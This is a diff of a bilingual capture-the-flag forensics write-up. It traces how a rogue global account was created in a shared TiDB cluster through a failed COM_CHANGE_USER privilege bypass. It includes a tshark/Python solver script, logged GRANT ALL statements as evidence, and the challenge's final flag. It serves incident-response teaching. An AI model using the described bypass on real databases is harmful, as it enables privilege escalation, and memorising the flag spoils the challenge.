+        <span class="n">streams</span><span class="o">.</span><span class="n">append</span><span class="p">((</span><span class="nb">int</span><span class="p">(</span><span class="n">row</span><span class="p">[</span><span class="mi">2</span><span class="p">]),</span> <span class="n">row</span><span class="p">[</span><span class="mi">1</span><span class="p">],</span> <span class="n">row</span><span class="p">[</span><span class="mi">3</span><span class="p">],</span> <span class="n">row</span><span class="p">[</span><span class="mi">4</span><span class="p">]))</span>
+<span class="nb">print</span><span class="p">(</span><span class="s2">&quot;[*] COM_CHANGE_USER suspects vers comptes nx_* :&quot;</span><span class="p">)</span>
+<span class="k">for</span> <span class="n">s</span><span class="p">,</span> <span class="n">ts</span><span class="p">,</span> <span class="n">src</span><span class="p">,</span> <span class="n">user</span> <span class="ow">in</span> <span class="n">streams</span><span class="p">:</span>
+    <span class="nb">print</span><span class="p">(</span><span class="sa">f</span><span class="s2">&quot;    stream=</span><span class="si">{</span><span class="n">s</span><span class="si">}</span><span class="s2"> ts=</span><span class="si">{</span><span class="n">ts</span><span class="si">}</span><span class="s2"> src=</span><span class="si">{</span><span class="n">src</span><span class="si">}</span><span class="s2"> user=</span><span class="si">{</span><span class="n">user</span><span class="si">}</span><span class="s2">&quot;</span><span class="p">)</span>
+
+<span class="c1"># 2) Pour chaque flux suspect : connexion initiale, échec du change-user, puis</span>
+<span class="c1">#    première requête privilégiée acceptée (réponse OK).</span>
+<span class="n">first_excess</span> <span class="o">=</span> <span class="kc">None</span>
+<span class="k">for</span> <span class="n">stream</span><span class="p">,</span> <span class="n">ts</span><span class="p">,</span> <span class="n">src</span><span class="p">,</span> <span class="n">nxuser</span> <span class="ow">in</span> <span class="nb">sorted</span><span class="p">(</span><span class="n">streams</span><span class="p">,</span> <span class="n">key</span><span class="o">=</span><span class="k">lambda</span> <span class="n">x</span><span class="p">:</span> <span class="n">x</span><span class="p">[</span><span class="mi">1</span><span class="p">]):</span>
+    <span class="n">fields</span> <span class="o">=</span> <span class="p">[</span><span class="s2">&quot;frame.number&quot;</span><span class="p">,</span> <span class="s2">&quot;frame.time_utc&quot;</span><span class="p">,</span> <span class="s2">&quot;mysql.command&quot;</span><span class="p">,</span> <span class="s2">&quot;mysql.user&quot;</span><span class="p">,</span>
+              <span class="s2">&quot;mysql.schema&quot;</span><span class="p">,</span> <span class="s2">&quot;mysql.query&quot;</span><span class="p">,</span> <span class="s2">&quot;mysql.response_code&quot;</span><span class="p">,</span>
+              <span class="s2">&quot;mysql.error_code&quot;</span><span class="p">,</span> <span class="s2">&quot;mysql.thread_id&quot;</span><span class="p">]</span>
+    <span class="n">rows</span> <span class="o">=</span> <span class="n">tshark</span><span class="p">(</span>
+        <span class="sa">f</span><span class="s2">&quot;tcp.stream==</span><span class="si">{</span><span class="n">stream</span><span class="si">}</span><span class="s2"> &amp;&amp; (mysql.command || mysql.login_request || &quot;</span>
+        <span class="s2">&quot;mysql.server_greeting || mysql.response_code || mysql.error_code)&quot;</span><span class="p">,</span>
+        <span class="n">fields</span><span class="p">,</span>
+    <span class="p">)</span>
+    <span class="n">login_user</span> <span class="o">=</span> <span class="kc">None</span>
+    <span class="n">conn_id</span> <span class="o">=</span> <span class="kc">None</span>
+    <span class="n">failed_change</span> <span class="o">=</span> <span class="kc">False</span>
+    <span class="n">pending_kind</span> <span class="o">=</span> <span class="kc">None</span>
+    <span class="n">pending_query</span> <span class="o">=</span> <span class="kc">None</span>
+    <span class="k">for</span> <span class="n">r</span> <span class="ow">in</span> <span class="n">rows</span><span class="p">:</span>
+        <span class="n">r</span> <span class="o">+=</span> <span class="p">[</span><span class="s2">&quot;&quot;</span><span class="p">]</span> <span class="o">*</span> <span class="p">(</span><span class="nb">len</span><span class="p">(</span><span class="n">fields</span><span class="p">)</span> <span class="o">-</span> <span class="nb">len</span><span class="p">(</span><span class="n">r</span><span class="p">))</span>
+        <span class="n">frame</span><span class="p">,</span> <span class="n">utc</span><span class="p">,</span> <span class="n">cmd</span><span class="p">,</span> <span class="n">user</span><span class="p">,</span> <span class="n">schema</span><span class="p">,</span> <span class="n">query</span><span class="p">,</span> <span class="n">resp</span><span class="p">,</span> <span class="n">err</span><span class="p">,</span> <span class="n">thread</span> <span class="o">=</span> <span class="n">r</span><span class="p">[:</span><span class="mi">9</span><span class="p">]</span>
+        <span class="k">if</span> <span class="n">thread</span><span class="p">:</span>
+            <span class="n">conn_id</span> <span class="o">=</span> <span class="nb">int</span><span class="p">(</span><span class="n">thread</span><span class="p">)</span>
+        <span class="k">if</span> <span class="n">user</span> <span class="ow">and</span> <span class="n">cmd</span> <span class="o">==</span> <span class="s2">&quot;&quot;</span> <span class="ow">and</span> <span class="n">login_user</span> <span class="ow">is</span> <span class="kc">None</span><span class="p">:</span>
+            <span class="n">login_user</span> <span class="o">=</span> <span class="n">user</span>
+        <span class="k">if</span> <span class="n">cmd</span> <span class="o">==</span> <span class="s2">&quot;17&quot;</span><span class="p">:</span>  <span class="c1"># COM_CHANGE_USER</span>
+            <span class="n">pending_kind</span> <span class="o">=</span> <span class="s2">&quot;change&quot;</span>
+            <span class="n">pending_query</span> <span class="o">=</span> <span class="kc">None</span>
+        <span class="k">elif</span> <span class="n">cmd</span> <span class="o">==</span> <span class="s2">&quot;3&quot;</span><span class="p">:</span>  <span class="c1"># COM_QUERY</span>
+            <span class="n">pending_kind</span> <span class="o">=</span> <span class="s2">&quot;query&quot;</span>
+            <span class="n">pending_query</span> <span class="o">=</span> <span class="n">query</span>
+        <span class="k">if</span> <span class="n">resp</span><span class="p">:</span>
+            <span class="n">ok</span> <span class="o">=</span> <span class="n">resp</span> <span class="o">==</span> <span class="s2">&quot;0x00&quot;</span>
+            <span class="k">if</span> <span class="n">pending_kind</span> <span class="o">==</span> <span class="s2">&quot;change&quot;</span><span class="p">:</span>
+                <span class="n">failed_change</span> <span class="o">=</span> <span class="ow">not</span> <span class="n">ok</span>
+                <span class="k">if</span> <span class="n">failed_change</span><span class="p">:</span>
+                    <span class="nb">print</span><span class="p">(</span><span class="sa">f</span><span class="s2">&quot;    [</span><span class="si">{</span><span class="n">utc</span><span class="si">}</span><span class="s2">] conn=</span><span class="si">{</span><span class="n">conn_id</span><span class="si">}</span><span class="s2"> COM_CHANGE_USER </span><span class="si">{</span><span class="n">user</span><span class="si">}</span><span class="s2"> -&gt; refusé (</span><span class="si">{</span><span class="n">err</span><span class="si">}</span><span class="s2">)&quot;</span><span class="p">)</span>
+            <span class="k">elif</span> <span class="n">pending_kind</span> <span class="o">==</span> <span class="s2">&quot;query&quot;</span><span class="p">:</span>
+                <span class="k">if</span> <span class="n">failed_change</span> <span class="ow">and</span> <span class="n">ok</span> <span class="ow">and</span> <span class="n">re</span><span class="o">.</span><span class="n">match</span><span class="p">(</span>
+                    <span class="sa">r</span><span class="s2">&quot;(?i)^\s*(SET\s+GLOBAL|CREATE\s+USER|GRANT\s+|ALTER\s+USER)&quot;</span><span class="p">,</span> <span class="n">pending_query</span>
+                <span class="p">):</span>
+                    <span class="nb">print</span><span class="p">(</span><span class="sa">f</span><span class="s2">&quot;[+] exécution hors privilèges : conn=</span><span class="si">{</span><span class="n">conn_id</span><span class="si">}</span><span class="s2"> &quot;</span>
+                          <span class="sa">f</span><span class="s2">&quot;stream=</span><span class="si">{</span><span class="n">stream</span><span class="si">}</span><span class="s2"> ts=</span><span class="si">{</span><span class="n">utc</span><span class="si">}</span><span class="s2"> query=</span><span class="si">{</span><span class="n">pending_query</span><span class="si">}</span><span class="s2">&quot;</span><span class="p">)</span>
+                    <span class="k">if</span> <span class="n">first_excess</span> <span class="ow">is</span> <span class="kc">None</span> <span class="ow">or</span> <span class="n">utc</span> <span class="o">&lt;</span> <span class="n">first_excess</span><span class="p">[</span><span class="s2">&quot;ts&quot;</span><span class="p">]:</span>
+                        <span class="n">first_excess</span> <span class="o">=</span> <span class="p">{</span>
+                            <span class="s2">&quot;conn&quot;</span><span class="p">:</span> <span class="n">conn_id</span><span class="p">,</span> <span class="s2">&quot;ts&quot;</span><span class="p">:</span> <span class="n">utc</span><span class="p">,</span> <span class="s2">&quot;stream&quot;</span><span class="p">:</span> <span class="n">stream</span><span class="p">,</span>
+                            <span class="s2">&quot;login&quot;</span><span class="p">:</span> <span class="n">login_user</span><span class="p">,</span> <span class="s2">&quot;query&quot;</span><span class="p">:</span> <span class="n">pending_query</span><span class="p">,</span>
+                        <span class="p">}</span>
+                <span class="n">pending_kind</span> <span class="o">=</span> <span class="kc">None</span>
+    <span class="k">if</span> <span class="n">first_excess</span> <span class="ow">and</span> <span class="n">first_excess</span><span class="p">[</span><span class="s2">&quot;stream&quot;</span><span class="p">]</span> <span class="o">==</span> <span class="n">stream</span><span class="p">:</span>
+        <span class="n">login_user_out</span> <span class="o">=</span> <span class="n">login_user</span>
+        <span class="c1"># Chercher le flux de création du principal global wc_cache_sync</span>
+<span class="nb">print</span><span class="p">(</span><span class="sa">f</span><span class="s2">&quot;[+] première exécution hors privilèges : conn=</span><span class="si">{</span><span class="n">first_excess</span><span class="p">[</span><span class="s1">&#39;conn&#39;</span><span class="p">]</span><span class="si">}</span><span class="s2"> &quot;</span>
+      <span class="sa">f</span><span class="s2">&quot;à </span><span class="si">{</span><span class="n">first_excess</span><span class="p">[</span><span class="s1">&#39;ts&#39;</span><span class="p">]</span><span class="si">}</span><span class="s2"> (</span><span class="si">{</span><span class="n">first_excess</span><span class="p">[</span><span class="s1">&#39;query&#39;</span><span class="p">]</span><span class="si">}</span><span class="s2">)&quot;</span><span class="p">)</span>
+<span class="c1"># On récupère l&#39;utilisateur de connexion du flux qui a créé wc_cache_sync</span>
+<span class="n">creator</span> <span class="o">=</span> <span class="n">tshark</span><span class="p">(</span><span class="s1">&#39;mysql.query contains &quot;CREATE USER&quot; &amp;&amp; mysql.query contains &quot;wc_cache_sync&quot;&#39;</span><span class="p">,</span>
+                 <span class="p">[</span><span class="s2">&quot;frame.number&quot;</span><span class="p">,</span> <span class="s2">&quot;frame.time_utc&quot;</span><span class="p">,</span> <span class="s2">&quot;tcp.stream&quot;</span><span class="p">,</span> <span class="s2">&quot;ip.src&quot;</span><span class="p">,</span> <span class="s2">&quot;mysql.query&quot;</span><span class="p">])</span>
+<span class="n">create_stream</span> <span class="o">=</span> <span class="nb">int</span><span class="p">(</span><span class="n">creator</span><span class="p">[</span><span class="mi">0</span><span class="p">][</span><span class="mi">2</span><span class="p">])</span>
+<span class="n">create_conn_rows</span> <span class="o">=</span> <span class="n">tshark</span><span class="p">(</span><span class="sa">f</span><span class="s2">&quot;tcp.stream==</span><span class="si">{</span><span class="n">create_stream</span><span class="si">}</span><span class="s2"> &amp;&amp; mysql.login_request&quot;</span><span class="p">,</span>
+                          <span class="p">[</span><span class="s2">&quot;frame.time_utc&quot;</span><span class="p">,</span> <span class="s2">&quot;mysql.user&quot;</span><span class="p">,</span> <span class="s2">&quot;mysql.schema&quot;</span><span class="p">])</span>
+<span class="n">create_login</span> <span class="o">=</span> <span class="n">create_conn_rows</span><span class="p">[</span><span class="mi">0</span><span class="p">][</span><span class="mi">1</span><span class="p">]</span> <span class="k">if</span> <span class="n">create_conn_rows</span> <span class="k">else</span> <span class="n">first_excess</span><span class="p">[</span><span class="s2">&quot;login&quot;</span><span class="p">]</span>
+<span class="nb">print</span><span class="p">(</span><span class="sa">f</span><span class="s2">&quot;[+] création du principal global : stream=</span><span class="si">{</span><span class="n">create_stream</span><span class="si">}</span><span class="s2"> login initial=</span><span class="si">{</span><span class="n">create_login</span><span class="si">}</span><span class="s2">&quot;</span><span class="p">)</span>
+
+<span class="c1"># 3) Client propriétaire des credentials su_2598</span>
+<span class="n">site_resp</span> <span class="o">=</span> <span class="n">sites_by_user</span><span class="p">[</span><span class="n">first_excess</span><span class="p">[</span><span class="s2">&quot;login&quot;</span><span class="p">]]</span>
+<span class="n">customer_id</span> <span class="o">=</span> <span class="n">site_resp</span><span class="p">[</span><span class="s2">&quot;customer_id&quot;</span><span class="p">]</span>
+<span class="nb">print</span><span class="p">(</span><span class="sa">f</span><span class="s2">&quot;[+] credentials </span><span class="si">{</span><span class="n">first_excess</span><span class="p">[</span><span class="s1">&#39;login&#39;</span><span class="p">]</span><span class="si">}</span><span class="s2"> -&gt; site </span><span class="si">{</span><span class="n">site_resp</span><span class="p">[</span><span class="s1">&#39;site_id&#39;</span><span class="p">]</span><span class="si">}</span><span class="s2"> &quot;</span>
+      <span class="sa">f</span><span class="s2">&quot;(</span><span class="si">{</span><span class="n">site_resp</span><span class="p">[</span><span class="s1">&#39;domain&#39;</span><span class="p">]</span><span class="si">}</span><span class="s2">, </span><span class="si">{</span><span class="n">site_resp</span><span class="p">[</span><span class="s1">&#39;hosting_node&#39;</span><span class="p">]</span><span class="si">}</span><span class="s2">) -&gt; client </span><span class="si">{</span><span class="n">customer_id</span><span class="si">}</span><span class="s2">&quot;</span><span class="p">)</span>
+
+<span class="c1"># 4) Connexions authentifiées en tant que wc_cache_sync, et écritures SQL</span>
+<span class="n">wc_logins</span> <span class="o">=</span> <span class="n">tshark</span><span class="p">(</span><span class="s1">&#39;mysql.login_request &amp;&amp; mysql.user==&quot;wc_cache_sync&quot;&#39;</span><span class="p">,</span>
+                   <span class="p">[</span><span class="s2">&quot;frame.number&quot;</span><span class="p">,</span> <span class="s2">&quot;frame.time_utc&quot;</span><span class="p">,</span> <span class="s2">&quot;tcp.stream&quot;</span><span class="p">,</span> <span class="s2">&quot;ip.src&quot;</span><span class="p">])</span>
+<span class="n">write_sites</span> <span class="o">=</span> <span class="p">{}</span>
+<span class="k">for</span> <span class="n">row</span> <span class="ow">in</span> <span class="n">wc_logins</span><span class="p">:</span>
+    <span class="n">stream</span> <span class="o">=</span> <span class="nb">int</span><span class="p">(</span><span class="n">row</span><span class="p">[</span><span class="mi">2</span><span class="p">])</span>
+    <span class="nb">print</span><span class="p">(</span><span class="sa">f</span><span class="s2">&quot;[*] wc_cache_sync login stream=</span><span class="si">{</span><span class="n">stream</span><span class="si">}</span><span class="s2"> ts=</span><span class="si">{</span><span class="n">row</span><span class="p">[</span><span class="mi">1</span><span class="p">]</span><span class="si">}</span><span class="s2"> src=</span><span class="si">{</span><span class="n">row</span><span class="p">[</span><span class="mi">3</span><span class="p">]</span><span class="si">}</span><span class="s2">&quot;</span><span class="p">)</span>
+    <span class="n">qrows</span> <span class="o">=</span> <span class="n">tshark</span><span class="p">(</span><span class="sa">f</span><span class="s2">&quot;tcp.stream==</span><span class="si">{</span><span class="n">stream</span><span class="si">}</span><span class="s2"> &amp;&amp; mysql.query&quot;</span><span class="p">,</span>
+                   <span class="p">[</span><span class="s2">&quot;frame.number&quot;</span><span class="p">,</span> <span class="s2">&quot;frame.time_utc&quot;</span><span class="p">,</span> <span class="s2">&quot;mysql.query&quot;</span><span class="p">])</span>
+    <span class="k">for</span> <span class="n">fr</span><span class="p">,</span> <span class="n">utc</span><span class="p">,</span> <span class="n">query</span> <span class="ow">in</span> <span class="n">qrows</span><span class="p">:</span>
+        <span class="k">if</span> <span class="n">re</span><span class="o">.</span><span class="n">match</span><span class="p">(</span><span class="sa">r</span><span class="s2">&quot;(?i)^\s*(INSERT|UPDATE|DELETE|REPLACE)\b&quot;</span><span class="p">,</span> <span class="n">query</span><span class="p">):</span>
+            <span class="n">m</span> <span class="o">=</span> <span class="n">re</span><span class="o">.</span><span class="n">search</span><span class="p">(</span><span class="sa">r</span><span class="s2">&quot;(?i)\b(sdb_\d+)\b&quot;</span><span class="p">,</span> <span class="n">query</span><span class="p">)</span>
+            <span class="k">if</span> <span class="ow">not</span> <span class="n">m</span><span class="p">:</span>
+                <span class="k">continue</span>
+            <span class="n">schema</span> <span class="o">=</span> <span class="n">m</span><span class="o">.</span><span class="n">group</span><span class="p">(</span><span class="mi">1</span><span class="p">)</span>
+            <span class="n">s</span> <span class="o">=</span> <span class="n">sites_by_schema</span><span class="p">[</span><span class="n">schema</span><span class="p">]</span>
+            <span class="nb">print</span><span class="p">(</span><span class="sa">f</span><span class="s2">&quot;    [+] écriture config: ts=</span><span class="si">{</span><span class="n">utc</span><span class="si">}</span><span class="s2"> </span><span class="si">{</span><span class="n">query</span><span class="p">[:</span><span class="mi">160</span><span class="p">]</span><span class="si">}</span><span class="s2">&quot;</span><span class="p">)</span>
+            <span class="nb">print</span><span class="p">(</span><span class="sa">f</span><span class="s2">&quot;        schéma </span><span class="si">{</span><span class="n">schema</span><span class="si">}</span><span class="s2"> -&gt; site </span><span class="si">{</span><span class="n">s</span><span class="p">[</span><span class="s1">&#39;site_id&#39;</span><span class="p">]</span><span class="si">}</span><span class="s2"> (</span><span class="si">{</span><span class="n">s</span><span class="p">[</span><span class="s1">&#39;domain&#39;</span><span class="p">]</span><span class="si">}</span><span class="s2">, client </span><span class="si">{</span><span class="n">s</span><span class="p">[</span><span class="s1">&#39;customer_id&#39;</span><span class="p">]</span><span class="si">}</span><span class="s2">)&quot;</span><span class="p">)</span>
+            <span class="n">write_sites</span><span class="p">[</span><span class="n">s</span><span class="p">[</span><span class="s2">&quot;site_id&quot;</span><span class="p">]]</span> <span class="o">=</span> <span class="n">s</span>
+
+<span class="k">assert</span> <span class="n">first_excess</span> <span class="ow">and</span> <span class="n">first_excess</span><span class="p">[</span><span class="s2">&quot;conn&quot;</span><span class="p">]</span> <span class="o">==</span> <span class="mi">2099704</span><span class="p">,</span> <span class="n">first_excess</span>
+<span class="k">assert</span> <span class="nb">len</span><span class="p">(</span><span class="n">write_sites</span><span class="p">)</span> <span class="o">==</span> <span class="mi">1</span><span class="p">,</span> <span class="n">write_sites</span><span class="o">.</span><span class="n">keys</span><span class="p">()</span>
+<span class="n">altered_site</span> <span class="o">=</span> <span class="nb">next</span><span class="p">(</span><span class="nb">iter</span><span class="p">(</span><span class="n">write_sites</span><span class="p">))</span>
+<span class="k">if</span> <span class="n">altered_site</span> <span class="o">!=</span> <span class="s2">&quot;st-ac73d0&quot;</span><span class="p">:</span>
+    <span class="nb">print</span><span class="p">(</span><span class="sa">f</span><span class="s2">&quot;[!] site modifié inattendu: </span><span class="si">{</span><span class="n">altered_site</span><span class="si">}</span><span class="s2">&quot;</span><span class="p">)</span>
+
+<span class="c1"># 5) Défaut produit : release notes TiDB 8.5.8, issue #69691</span>
+<span class="n">ISSUE</span> <span class="o">=</span> <span class="mi">69691</span>
+<span class="nb">print</span><span class="p">(</span><span class="s2">&quot;[+] Cause racine : COM_CHANGE_USER échoué laisse la session TiDB dans un état &quot;</span>
+      <span class="s2">&quot;incohérent (release notes TiDB 8.5.8, issue #69691).&quot;</span><span class="p">)</span>
+<span class="n">flag</span> <span class="o">=</span> <span class="sa">f</span><span class="s2">&quot;shellmates</span><span class="se">{{</span><span class="si">{</span><span class="n">customer_id</span><span class="si">}</span><span class="s2">_</span><span class="si">{</span><span class="n">first_excess</span><span class="p">[</span><span class="s1">&#39;conn&#39;</span><span class="p">]</span><span class="si">}</span><span class="s2">_</span><span class="si">{</span><span class="n">altered_site</span><span class="si">}</span><span class="s2">_</span><span class="si">{</span><span class="n">ISSUE</span><span class="si">}</span><span class="se">}}</span><span class="s2">&quot;</span>
+<span class="nb">print</span><span class="p">(</span><span class="s2">&quot;FLAG:&quot;</span><span class="p">,</span> <span class="n">flag</span><span class="p">)</span></code></pre></div>
+<p>Le flag final est donc :</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>shellmates{C-739904_2099704_st-ac73d0_69691}</code></pre></div>
+      </div>
+      <div class="article-body" data-lang-body="en" hidden>
+<p>Thornwick Sites hosts WordPress/WooCommerce websites. Each site has a database on <strong>SiteDB</strong>, a shared TiDB cluster. Every site gets a dedicated account (<code>su_&lt;n&gt;</code>) that should only have rights on its own schema (<code>sdb_&lt;n&gt;</code>). Customers are administrators of their WordPress instance and can therefore install plugins, which run PHP inside the site&rsquo;s container.</p>
+<p>The hourly privilege-drift check (<code>grant-drift</code>) found an unprovisioned principal, <code>wc_cache_sync@%</code>, holding <strong>global</strong> privileges. The SOC preserved:</p>
 <ul>
-<li><strong>Ne pas se fier au compte de service</strong> : <code>wc_cache_sync</code> ressemble à un
-  compte interne légitime, mais il est absent du registre
-  <code>service-accounts.csv</code> et a été créé par une connexion cliente.</li>
-<li><strong>Corréler les identifiants à plusieurs niveaux</strong> : <code>conn=2100668</code> dans
-  <code>tidb.log</code> se retrouve dans le pcap via le <code>mysql.thread_id</code> du paquet
-  d&rsquo;accueil MySQL ; le flux TCP donne l&rsquo;IP source <code>10.84.17.43</code>, que les logs
-  nginx relient au site <code>corvanestudio.test</code> et donc au client C-739904.</li>
-<li><strong>Un <code>COM_CHANGE_USER</code> échoué n&rsquo;est pas anodin</strong> : dans les versions TiDB
-  vulnérables, il laisse la session dans un état incohérent ; les statements
-  suivants peuvent contourner les contrôles de privilèges. C&rsquo;est un défaut
-  produit (issue #69691, corrigé dans TiDB 8.5.8), pas une erreur de
-  configuration de <code>su_2598</code>.</li>
-<li><strong>Distinguer les opérations légitimes des actions malveillantes</strong> :</li>
-<li><code>svc_tunables@10.84.22.55</code> exécute des <code>SET GLOBAL</code> toutes les 10 minutes
-    (17:49:28, 17:59:28, 18:09:28, &hellip;), mais depuis l&rsquo;IP de service
-    <code>10.84.22.55</code> ; le <code>SET GLOBAL</code> de 18:00:22 vient de <code>10.84.17.43</code> et
-    suit un <code>COM_CHANGE_USER</code> refusé.</li>
-<li><code>svc_backup@10.84.22.60</code> (conns 2101838/40/42/44/46) lit tous les schémas
-    pendant le dump logique de 18:12:43 à 18:22:44 : c&rsquo;est un backup légitime,
-    pas une exfiltration.</li>
-<li><code>svc_credcheck@10.84.22.45</code> utilise normalement <code>COM_CHANGE_USER</code> pour
-    vérifier les identifiants toutes les 10 minutes ; il faut chercher les
-    échecs d&rsquo;authentification sur des comptes aléatoires <code>nx_*</code> suivis
-    d&rsquo;activité SQL.</li>
-<li><strong>Lire aussi les logs web</strong> : le pcap montre <em>comment</em> la base a été
-  compromise, mais les logs nginx montrent <em>qui</em> a introduit le plugin PHP
-  (<code>perf-cache-tools</code>) et sur quels sites.</li>
-<li><strong>Bon réflexe de vérification</strong> : le schéma écrit (<code>sdb_2456</code>) appartient à
-  un autre client (Marrowby Outfitters), pas à l&rsquo;attaquant ; c&rsquo;est le site
-  victime dont la configuration a été changée.</li>
+<li>a full 45-minute capture of the SQL port of <code>sitedb-sql-1</code> (<code>sitedb-sql-1-span-20261216T1748Z.pcapng</code>, 464,991 packets);</li>
+<li><code>tidb.log</code> from the SQL node;</li>
+<li>nginx access logs from the four hosting nodes;</li>
+<li>provisioning, credential-check and backup logs;</li>
+<li>the <code>grant-drift</code> report and the site/service-account inventory.</li>
 </ul>
-<h2 id="scripts-et-notes">Scripts et notes</h2>
+<p>The <code>CASE-HANDOFF.md</code> brief asks for four things: the <strong>responsible customer</strong> (<code>customer_id</code>), the <strong>TiDB connection ID</strong> of the first execution of a query not allowed by the customer&rsquo;s rights (<code>connection_id</code>), the <strong>altered site</strong> (<code>site_id</code>) whose stored configuration was modified through the unauthorized principal, and the <strong>root cause</strong>, meaning the upstream TiDB issue number for the product defect (no CVE), as listed in the public release notes. The flag format is:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>shellmates{&lt;customer_id&gt;_&lt;connection_id&gt;_&lt;site_id&gt;_&lt;issue_number&gt;}</code></pre></div>
+<h2 id="en-a-global-account-that-should-never-have-existed">A global account that should never have existed</h2>
+<p>I start with the alert that triggered the investigation, the <code>grant-drift</code> report:</p>
+<div class="code-block" data-lang="bash"><div class="code-head"><span class="code-lang">bash</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>cat<span class="w"> </span>evidence/grant-drift/grant-drift-20261216T1834Z.json</code></pre></div>
+<p>Excerpt:</p>
+<div class="code-block" data-lang="json"><div class="code-head"><span class="code-lang">json</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="p">{</span>
+<span class="w">  </span><span class="nt">&quot;generated_utc&quot;</span><span class="p">:</span><span class="w"> </span><span class="s2">&quot;2026-12-16T18:33:56Z&quot;</span><span class="p">,</span>
+<span class="w">  </span><span class="nt">&quot;principals_observed&quot;</span><span class="p">:</span><span class="w"> </span><span class="mi">61</span><span class="p">,</span>
+<span class="w">  </span><span class="nt">&quot;principals_expected&quot;</span><span class="p">:</span><span class="w"> </span><span class="mi">60</span><span class="p">,</span>
+<span class="w">  </span><span class="nt">&quot;findings&quot;</span><span class="p">:</span><span class="w"> </span><span class="p">[</span>
+<span class="w">    </span><span class="p">{</span>
+<span class="w">      </span><span class="nt">&quot;principal&quot;</span><span class="p">:</span><span class="w"> </span><span class="s2">&quot;wc_cache_sync@%&quot;</span><span class="p">,</span>
+<span class="w">      </span><span class="nt">&quot;issue&quot;</span><span class="p">:</span><span class="w"> </span><span class="s2">&quot;principal not in provisioning inventory or service-account register&quot;</span><span class="p">,</span>
+<span class="w">      </span><span class="nt">&quot;plugin&quot;</span><span class="p">:</span><span class="w"> </span><span class="s2">&quot;mysql_native_password&quot;</span><span class="p">,</span>
+<span class="w">      </span><span class="nt">&quot;password_last_changed_utc&quot;</span><span class="p">:</span><span class="w"> </span><span class="s2">&quot;2026-12-16 18:06:02&quot;</span><span class="p">,</span>
+<span class="w">      </span><span class="nt">&quot;global_privileges&quot;</span><span class="p">:</span><span class="w"> </span><span class="p">[</span>
+<span class="w">        </span><span class="s2">&quot;SUPER&quot;</span><span class="p">,</span><span class="w"> </span><span class="s2">&quot;CREATE_USER&quot;</span><span class="p">,</span><span class="w"> </span><span class="s2">&quot;GRANT&quot;</span><span class="p">,</span><span class="w"> </span><span class="s2">&quot;SELECT&quot;</span><span class="p">,</span><span class="w"> </span><span class="s2">&quot;INSERT&quot;</span><span class="p">,</span><span class="w"> </span><span class="s2">&quot;UPDATE&quot;</span><span class="p">,</span>
+<span class="w">        </span><span class="s2">&quot;DELETE&quot;</span><span class="p">,</span><span class="w"> </span><span class="s2">&quot;DROP&quot;</span><span class="p">,</span><span class="w"> </span><span class="s2">&quot;PROCESS&quot;</span><span class="p">,</span><span class="w"> </span><span class="s2">&quot;SHUTDOWN&quot;</span>
+<span class="w">      </span><span class="p">],</span>
+<span class="w">      </span><span class="nt">&quot;severity&quot;</span><span class="p">:</span><span class="w"> </span><span class="s2">&quot;high&quot;</span>
+<span class="w">    </span><span class="p">}</span>
+<span class="w">  </span><span class="p">]</span>
+<span class="p">}</span></code></pre></div>
+<p>The report already gives a precise timestamp: <code>password_last_changed_utc = 2026-12-16 18:06:02</code>. The <code>service-accounts.csv</code> inventory confirms that <code>wc_cache_sync</code> is not a legitimate service account: it has no business being in the cluster, even though its name sounds like a harmless WordPress cache component.</p>
+<p>I then look for its creation in the SQL node log:</p>
+<div class="code-block" data-lang="bash"><div class="code-head"><span class="code-lang">bash</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>grep<span class="w"> </span>-n<span class="w"> </span><span class="s1">&#39;wc_cache_sync&#39;</span><span class="w"> </span>evidence/sitedb-sql-1/tidb.log</code></pre></div>
+<p>Two &ldquo;CRUCIAL OPERATION&rdquo; lines stand out, both on the same connection:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>[... 18:06:02.605 +00:00] [INFO] [session.go:4322] [&quot;CRUCIAL OPERATION&quot;]
+  [conn=2100668] [schemaVersion=876]
+  [&quot;secure text&quot;=&quot;create user {wc_cache_sync@% password = ***}&quot;] [user=]
+
+[... 18:06:02.618 +00:00] [INFO] [session.go:4322] [&quot;CRUCIAL OPERATION&quot;]
+  [conn=2100668] [schemaVersion=876]
+  [&quot;secure text&quot;=&quot;GRANT ALL PRIVILEGES ON *.* TO &#39;wc_cache_sync&#39;@&#39;%&#39; WITH GRANT OPTION&quot;]
+  [user=]</code></pre></div>
+<p>Connection <strong>2100668</strong> ran <code>CREATE USER</code> and then <code>GRANT ALL ... ON *.* WITH GRANT OPTION</code>. One detail immediately catches my eye: the <code>[user=]</code> field is <strong>empty</strong>, whereas legitimate operations display something like <code>[user=svc_siteprov@10.84.22.40]</code>. Who owns this connection, and how did it gain such power?</p>
+<h2 id="en-mapping-connection-2100668-back-to-the-capture">Mapping connection 2100668 back to the capture</h2>
+<p>Customer MySQL traffic is in clear text in the pcap: both queries and responses are visible. There is one display trap to watch out for, though: <code>capinfos</code> may show times in local time (CET, <code>+01:00</code>), giving the impression of a one-hour offset against the logs. The pcap and all logs are in UTC, so I consistently use <code>frame.time_utc</code> in <code>tshark</code>.</p>
+<p>I extract the relevant MySQL fields:</p>
+<div class="code-block" data-lang="bash"><div class="code-head"><span class="code-lang">bash</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>tshark<span class="w"> </span>-r<span class="w"> </span>evidence/sitedb-mirror/sitedb-sql-1-span-20261216T1748Z.pcapng<span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>-Y<span class="w"> </span><span class="s1">&#39;mysql&#39;</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>-T<span class="w"> </span>fields<span class="w"> </span>-e<span class="w"> </span>frame.number<span class="w"> </span>-e<span class="w"> </span>frame.time_utc<span class="w"> </span>-e<span class="w"> </span>tcp.stream<span class="w"> </span><span class="se">\</span>
